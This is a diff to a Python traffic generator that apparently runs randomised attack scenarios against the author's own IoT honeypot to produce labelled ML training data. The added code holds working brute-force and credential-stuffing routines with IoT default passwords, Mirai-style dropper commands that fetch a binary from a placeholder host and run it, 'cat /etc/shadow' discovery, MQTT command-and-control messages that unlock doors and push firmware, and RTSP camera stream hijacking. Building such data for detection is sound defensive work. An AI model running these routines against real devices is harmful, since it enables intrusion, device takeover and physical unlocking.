@@ -388,6 +388,233 @@ def scn_benign(cfg):
     rtsp_request(cfg.rtsp_host, cfg.rtsp_port, "OPTIONS", "/", 1)
 
 
+# ── --vary: randomised variants (ML training data) ─────────────────────────
+# The fixed scenarios above are the reproducible demo. For training data every run
+# draws its own intensity, protocol and tooling, so that classes overlap the way real
+# traffic does (a short brute force looks like a scan, a careful bot runs 2 commands …).
+def telnet_session(cfg, user, pw, commands=()):
+    try:
+        s = socket.create_connection((cfg.telnet_host, cfg.telnet_port), timeout=6)
+        s.settimeout(4)
+
+        def rd():
+            try:
+                s.recv(2048)
+            except Exception:
+                pass
+        time.sleep(0.3); rd()
+        s.sendall(user.encode() + b"\r\n"); time.sleep(0.2); rd()
+        s.sendall(pw.encode() + b"\r\n"); time.sleep(random.uniform(0.5, 1.3)); rd()
+        for c in commands:
+            s.sendall(c.encode() + b"\r\n"); time.sleep(random.uniform(0.1, 0.5)); rd()
+        s.sendall(b"exit\r\n")
+        s.close()
+    except Exception:
+        pass
+
+
+def login_any(cfg, creds, proto):
+    for user, pw in creds:
+        if proto == "ssh":
+            try:
+                ssh_connect(cfg.host, cfg.ssh_port, user, pw)
+            except Exception:
+                pass
+        elif proto == "telnet":
+            telnet_session(cfg, user, pw)
+        else:
+            http_form_login(cfg.http_host, cfg.http_port, user, pw)
+        jitter(0.02, 0.4)
+
+
+def v_scan(cfg):
+    ports = [cfg.ssh_port, cfg.telnet_port, cfg.http_port, cfg.lock_port, cfg.sensor_port, cfg.mqtt_port, cfg.rtsp_port]
+    for p in random.sample(ports, random.randint(2, len(ports))) * random.choice([1, 1, 2]):
+        banner_grab(cfg.host, p, timeout=random.choice([1, 3]))
+        jitter(0.0, 0.5)
+
+
+def v_brute(cfg):
+    creds = random.sample(cfg.creds, min(len(cfg.creds), random.randint(3, 25)))
+    login_any(cfg, creds, random.choice(["ssh", "ssh", "telnet", "http"]))
+
+
+def v_stuffing(cfg):
+    pw = random.choice(["123456", "password", "admin", "12345", "default", "1234"])
+    users = random.sample(["root", "admin", "user", "test", "guest", "support", "oracle", "ubnt", "pi"],
+                          random.randint(3, 8))
+    login_any(cfg, [(u, pw) for u in users], random.choice(["ssh", "telnet"]))
+
+
+DROPPERS = [
+    "cd /tmp; wget http://{h}/{f} -O .x; chmod 777 .x; ./.x",
+    "cd /var/run || cd /tmp; busybox wget http://{h}/bins/{f}; chmod +x {f}; ./{f} {f}.selfrep",
+    "curl -s http://{h}/{f}.sh | sh",
+    "cd /tmp; tftp -g -r {f} {h}; chmod 777 {f}; ./{f}",
+    "wget {h}/{f}.sh -O- | sh",
+    "cd /dev/shm; echo -ne '\\x7fELF\\x01\\x01\\x01\\x00' > .d; chmod +x .d; ./.d",
+    "/bin/busybox ECCHI; cd /tmp; /bin/busybox wget http://{h}/{f}; sh {f}",
+]
+
+
+def v_payload(cfg):
+    hit = None
+    for user, pw in random.sample(cfg.creds, min(len(cfg.creds), random.randint(1, 8))):
+        try:
+            ssh_connect(cfg.host, cfg.ssh_port, user, pw)
+            hit = (user, pw)
+            break
+        except Exception:
+            continue
+    host = f"198.51.100.{random.randint(2, 250)}"
+    fname = random.choice(["arm7", "mips", "x86", "bins.sh", "mpsl", "ppc"])
+    cmd = random.choice(DROPPERS).format(h=host, f=fname)
+    if random.random() < 0.4:
+        cmd = "; ".join(random.sample(["enable", "system", "shell", "sh"], random.randint(1, 4)) + [cmd])
+    if hit:
+        try:
+            ssh_connect(cfg.host, cfg.ssh_port, hit[0], hit[1], commands=[cmd])
+        except Exception:
+            pass
+    else:
+        telnet_session(cfg, "root", "vizxv", [cmd])
+
+
+EXTRA_CMDS = ["cat /etc/shadow", "netstat -an", "df -h", "uptime", "cat /proc/version", "w", "hostname",
+              "ls -la /", "cat /etc/hosts", "route -n", "dmesg", "ps aux", "lockctl status", "sensorctl"]
+
+
+def v_discovery(cfg):
+    cmds = random.sample(DISCOVERY_CMDS + EXTRA_CMDS, random.randint(2, 12))
+    if random.random() < 0.5:
+        user, pw = random.choice([("root", "root"), ("admin", "admin"), ("root", "12345")])
+        try:
+            ssh_connect(cfg.host, cfg.ssh_port, user, pw, commands=cmds)
+        except Exception:
+            pass
+    else:
+        telnet_session(cfg, "root", random.choice(["vizxv", "xc3511", "root"]), cmds)
+
+
+C2_MSGS = [("lock/cmd", "unlock"), ("lock/set", '{"action":"unlock"}'), ("sensor/config/set", '{"temp_threshold":"15"}'),
+           ("sensor/cmd", "interval=1"), ("camera/cmd", "stop"), ("bot/report", "online"), ("c2/{n}", "ping"),
+           ("devices/cmd", "update http://198.51.100.7/fw.bin"), ("lock/cmd", "lock")]
+
+
+def v_c2(cfg):
+    try:
+        m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+        m.connect(cid=random.choice(["mirai_", "bot", "x", "dev-"]) + str(random.randint(1000, 99999)))
+        if random.random() < 0.7:
+            m.subscribe(random.choice(["#", "+/#", "$SYS/#"]))
+        for topic, msg in random.sample(C2_MSGS, random.randint(2, len(C2_MSGS))):
+            m.publish(topic.format(n=random.randint(1, 99)), msg)
+            jitter(0.05, 0.4)
+        m.disconnect()
+    except Exception:
+        pass
+
+
+def v_webscan(cfg):
+    port = random.choice([cfg.http_port, cfg.http_port, cfg.lock_port, cfg.sensor_port])
+    for path in random.sample(SCANNER_PATHS, random.randint(4, len(SCANNER_PATHS))):
+        http_get(f"http://{cfg.http_host}:{port}{path}", timeout=4)
+        jitter(0.0, 0.2)
+
+
+def v_ics(cfg):
+    how = random.choice(["rest", "telnet", "mqtt", "hmi"])
+    if how == "rest":
+        st, body = http_get(f"http://{cfg.http_host}:{cfg.lock_port}/api/v1/auth",
+                            data=json.dumps({"username": "admin", "password": random.choice(["admin", "4711"])}).encode(),
+                            headers={"Content-Type": "application/json"})
+        try:
+            tok = json.loads(body).get("token")
+        except Exception:
+            tok = None
+        if tok:
+            http_get(f"http://{cfg.http_host}:{cfg.lock_port}/api/v1/lock?token={tok}",
+                     data=json.dumps({"action": random.choice(["unlock", "lock"])}).encode(),
+                     headers={"Content-Type": "application/json"})
+    elif how == "telnet":
+        telnet_session(cfg, "admin", "admin", [f"sensorctl set temp_threshold {random.randint(10, 200)}"])
+    elif how == "mqtt":
+        try:
+            m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+            m.connect(cid="hmi" + str(random.randint(1, 999)))
+            m.publish(random.choice(["lock/cmd", "sensor/config/set"]),
+                      random.choice(["unlock", '{"pressure_threshold":"90"}']))
+            m.disconnect()
+        except Exception:
+            pass
+    else:
+        http_get(f"http://{cfg.http_host}:{cfg.sensor_port}/config", auth=("admin", "admin"),
+                 data=urllib.parse.urlencode({"temp_threshold": random.randint(10, 200)}).encode(),
+                 headers={"Content-Type": "application/x-www-form-urlencoded"})
+
+
+ROUTES = ["/cam/realmonitor", "/stream1", "/live", "/onvif1", "/0", "/video.h264", "/mpeg4",
+          "/axis-media/media.amp", "/nphMotionJpeg", "/ch01", "/h264", "/live.sdp", "/11", "/media/video1"]
+
+
+def v_camera(cfg):
+    auth = random.choice(["", "Authorization: Basic " + base64.b64encode(b"admin:admin").decode() + "\r\n"])
+    for i, r in enumerate(random.sample(ROUTES, random.randint(3, len(ROUTES)))):
+        rtsp_request(cfg.rtsp_host, cfg.rtsp_port, "DESCRIBE", r, i + 1, auth, timeout=4)
+        jitter(0.0, 0.2)
+
+
+def v_stream(cfg):
+    user, pw = random.choice([("admin", "admin"), ("admin", "12345"), ("admin", "888888"), ("root", "xmhdipc")])
+    if random.random() < 0.5:
+        http_form_login(cfg.http_host, cfg.http_port, user, pw)
+    auth = "Authorization: Basic " + base64.b64encode(f"{user}:{pw}".encode()).decode() + "\r\n"
+    try:
+        s = socket.create_connection((cfg.rtsp_host, cfg.rtsp_port), timeout=5)
+        s.settimeout(5)
+        url = f"rtsp://{cfg.rtsp_host}:{cfg.rtsp_port}" + random.choice(["/cam/realmonitor", "/Streaming/Channels/101", "/live"])
+        n = [1]
+
+        def send(method, extra="", track=""):
+            s.sendall(f"{method} {url}{track} RTSP/1.0\r\nCSeq: {n[0]}\r\n{auth}{extra}\r\n".encode())
+            n[0] += 1
+            return s.recv(2048).decode("utf-8", "replace")
+        send("DESCRIBE")
+        r = send("SETUP", "Transport: RTP/AVP;unicast;client_port=5000-5001\r\n", "/trackID=0")
+        sess = next((l.split(":", 1)[1].split(";")[0].strip() for l in r.splitlines() if l.lower().startswith("session:")), "")
+        send("PLAY", f"Session: {sess}\r\n")
+        time.sleep(random.uniform(0.2, 3))
+        send("TEARDOWN", f"Session: {sess}\r\n")
+        s.close()
+    except Exception:
+        pass
+
+
+def v_benign(cfg):
+    kind = random.choice(["banner", "http", "mqtt", "rtsp", "ssh-banner"])
+    if kind == "banner":
+        banner_grab(cfg.host, random.choice([cfg.telnet_port, cfg.ssh_port]))
+    elif kind == "http":
+        http_get(f"http://{cfg.http_host}:{random.choice([cfg.http_port, cfg.lock_port])}/", timeout=4)
+    elif kind == "mqtt":
+        try:                                      # an ordinary dashboard client reading one value
+            m = MQTT(cfg.mqtt_host, cfg.mqtt_port)
+            m.connect(cid="ha-" + str(random.randint(1, 999)))
+            m.subscribe(random.choice(["sensor/temperature", "lock/status", "camera/motion"]))
+            time.sleep(random.uniform(0.2, 1.5))
+            m.disconnect()
+        except Exception:
+            pass
+    elif kind == "rtsp":
+        rtsp_request(cfg.rtsp_host, cfg.rtsp_port, "OPTIONS", "/", 1)
+    else:
+        banner_grab(cfg.host, cfg.ssh_port)
+
+
+VARIED = {"scan": v_scan, "brute": v_brute, "stuffing": v_stuffing, "payload": v_payload, "discovery": v_discovery,
+          "c2": v_c2, "webscan": v_webscan, "ics": v_ics, "camera": v_camera, "stream": v_stream, "benign": v_benign}
+
+
 # ML class each scenario is meant to produce (ground truth, independent of the rules)
 SCENARIO_CLASS = {
     "scan": "port_scan", "brute": "brute_force", "stuffing": "brute_force", "payload": "malware_delivery",
@@ -451,6 +678,8 @@ def main():
                     help="append one JSON line per scenario run (class, source IPs, start, end)")
     ap.add_argument("--seen-as", action="append",
                     help="extra source IP under which the honeypot sees this machine (NAT)")
+    ap.add_argument("--vary", action="store_true",
+                    help="randomised scenario variants (training data for Module 8)")
     ap.add_argument("--gap", type=float, default=0.4,
                     help="seconds between scenarios; HTTP sessions stay open for 300 s, so use 310 for clean labels")
     ap.add_argument("--confirm-own-honeypot", action="store_true",
@@ -483,7 +712,7 @@ def main():
         for name in names:
             start = time.time()
             try:
-                SCENARIOS[name](cfg)
+                (VARIED if cfg.vary else SCENARIOS)[name](cfg)
             except Exception as e:
                 log(name, f"error: {e}")
             record_truth(cfg, name, start, time.time())
